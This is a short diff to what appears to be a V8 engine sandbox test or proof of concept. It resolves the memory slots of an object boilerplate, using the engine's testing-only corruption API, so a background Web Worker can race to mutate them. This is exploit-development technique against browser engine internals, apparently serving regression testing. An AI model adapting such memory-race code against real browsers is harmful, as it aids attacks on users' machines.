@@ -38,12 +38,15 @@ if (!boilerplate) {
 
 let boilerplateAddr = Sandbox.getAddressOf(boilerplate);
 
-// 4. Map target memory slots under 4GB compressed sandbox base.
-// Offset 28 -> Property 1 (b: 2) value slot
-// Offset 36 -> Property 2 (nested) value slot
-//              (compressed ArrayBoilerplate pointer)
-let targetSlot = boilerplateAddr + 28;
-let boilerplateArrayVal = readPtr(boilerplateAddr + 36);
+// 4. Resolve the ObjectBoilerplateDescription key/value slots to race on.
+const kObjectBoilerplateObjectsOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor('OBJECT_BOILERPLATE_DESCRIPTION_TYPE'),
+    'objects');
+// Property 1 (b: 2) value slot -> objects[3]
+// Property 2 (nested) value slot (compressed ArrayBoilerplate pointer) -> objects[5]
+let targetSlot = boilerplateAddr + kObjectBoilerplateObjectsOffset + 3 * 4;
+let boilerplateArrayVal =
+    readPtr(boilerplateAddr + kObjectBoilerplateObjectsOffset + 5 * 4);
 
 // 5. Spawn background Web Worker to concurrently race and mutate the value.
 // Uses a finite high-count loop (50k iterations) to safely exit without
